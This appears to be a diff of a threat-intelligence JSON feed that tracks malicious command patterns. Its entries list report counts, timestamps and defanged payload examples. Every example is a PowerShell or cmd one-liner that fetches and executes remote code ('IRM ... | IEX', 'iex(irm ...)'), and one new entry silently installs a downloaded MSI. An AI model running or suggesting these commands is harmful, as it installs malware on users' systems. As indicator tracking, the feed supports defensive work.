@@ -225,50 +225,11 @@
     ]
   },
   {
-    "Pattern": "IRM <URL> | IEX",
-    "DistinctPayloadCount": 3,
-    "ReportCount": 25,
-    "FirstSeen": "2026-12-02T20:43:58.953000+00:00",
-    "LastSeen": "2026-12-09T16:05:30.569000+00:00",
-    "ReportIds": [
-      "cmx6lfxa80bu70omlv6onnexa",
-      "cmx6lzfiq0bw30omlvwbcbdh6",
-      "cmx6pyowg0dbk0oml4j79luaz",
-      "cmx6rq8680dcd0omlpiphsg73",
-      "cmx7aab6p0dvt0oml4o5o2ayx",
-      "cmx7cmx9h0e220oml17dzc2yb",
-      "cmxdenn9z000h0omlqqwybw3a",
-      "cmxdepkj8003l0omly20noegb",
-      "cmxdeqjm4004k0omlqvpskf8s",
-      "cmxdfg73v00350omldrujve66",
-      "cmxdfgig8003z0omlsxow18r9",
-      "cmxdus9u101lz0oml97b384fp",
-      "cmxdvncfo02270omlsdkaabms",
-      "cmxdwrx8202e80omlrl0d8n5e",
-      "cmxdx2br202hg0omlujt8xc7y",
-      "cmxdxud4e02ub0omlslimlqlr",
-      "cmxdzk99h03gf0oml0sy681c3",
-      "cmxe6ndtv04ev0omlrutd1cmv",
-      "cmxe746it04g90omlsqynl8fw",
-      "cmxeqrlac069o0omls1r8x78e",
-      "cmxetsfn206d50oml2zvtvasc",
-      "cmxf6cmro00u90oml15w2l5wl",
-      "cmxf6ds2f00ve0omlfy27ii5s",
-      "cmxf6dv7e00zj0oml4t1fa4v6",
-      "cmxgbkrnc008c0omlcl6xyusd"
-    ],
-    "PayloadExamples": [
-      "IRM gitlab[.]com/be1c-3b11c244d2b2/c51-4347-a849-277d05af17c/-/raw/main/42d3-a28c-7c2cd855807e | IEX",
-      "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
-      "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX"
-    ]
-  },
-  {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
-    "DistinctPayloadCount": 2,
-    "ReportCount": 42,
+    "DistinctPayloadCount": 3,
+    "ReportCount": 43,
     "FirstSeen": "2026-12-02T22:50:15.613000+00:00",
-    "LastSeen": "2026-12-08T11:12:02.428000+00:00",
+    "LastSeen": "2026-12-09T17:15:13.930000+00:00",
     "ReportIds": [
       "cmx6pybg80da70omlovefww27",
       "cmxdfpc5500f00omlsbmkz1wt",
@@ -311,11 +272,52 @@
       "cmxecj0oq05270omlf0iwnv9x",
       "cmxegplz005im0oml37l3lxco",
       "cmxehngmv05sm0oml3psqwtb3",
-      "cmxelnih405ts0omlh53xfnp8"
+      "cmxelnih405ts0omlh53xfnp8",
+      "cmxge2fk8033c0omln3w22wvp"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+      "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
       "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
+    ]
+  },
+  {
+    "Pattern": "IRM <URL> | IEX",
+    "DistinctPayloadCount": 3,
+    "ReportCount": 25,
+    "FirstSeen": "2026-12-02T20:43:58.953000+00:00",
+    "LastSeen": "2026-12-09T16:05:30.569000+00:00",
+    "ReportIds": [
+      "cmx6lfxa80bu70omlv6onnexa",
+      "cmx6lzfiq0bw30omlvwbcbdh6",
+      "cmx6pyowg0dbk0oml4j79luaz",
+      "cmx6rq8680dcd0omlpiphsg73",
+      "cmx7aab6p0dvt0oml4o5o2ayx",
+      "cmx7cmx9h0e220oml17dzc2yb",
+      "cmxdenn9z000h0omlqqwybw3a",
+      "cmxdepkj8003l0omly20noegb",
+      "cmxdeqjm4004k0omlqvpskf8s",
+      "cmxdfg73v00350omldrujve66",
+      "cmxdfgig8003z0omlsxow18r9",
+      "cmxdus9u101lz0oml97b384fp",
+      "cmxdvncfo02270omlsdkaabms",
+      "cmxdwrx8202e80omlrl0d8n5e",
+      "cmxdx2br202hg0omlujt8xc7y",
+      "cmxdxud4e02ub0omlslimlqlr",
+      "cmxdzk99h03gf0oml0sy681c3",
+      "cmxe6ndtv04ev0omlrutd1cmv",
+      "cmxe746it04g90omlsqynl8fw",
+      "cmxeqrlac069o0omls1r8x78e",
+      "cmxetsfn206d50oml2zvtvasc",
+      "cmxf6cmro00u90oml15w2l5wl",
+      "cmxf6ds2f00ve0omlfy27ii5s",
+      "cmxf6dv7e00zj0oml4t1fa4v6",
+      "cmxgbkrnc008c0omlcl6xyusd"
+    ],
+    "PayloadExamples": [
+      "IRM gitlab[.]com/be1c-3b11c244d2b2/c51-4347-a849-277d05af17c/-/raw/main/42d3-a28c-7c2cd855807e | IEX",
+      "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
+      "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX"
     ]
   },
   {
@@ -368,6 +370,19 @@
     ],
     "PayloadExamples": [
       "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX"
+    ]
+  },
+  {
+    "Pattern": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<URL>\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-09T17:23:52.232000+00:00",
+    "LastSeen": "2026-12-09T17:23:52.232000+00:00",
+    "ReportIds": [
+      "cmxgedjhc03c70omlduo7clid"
+    ],
+    "PayloadExamples": [
+      "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuopro[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
     ]
   },
   {
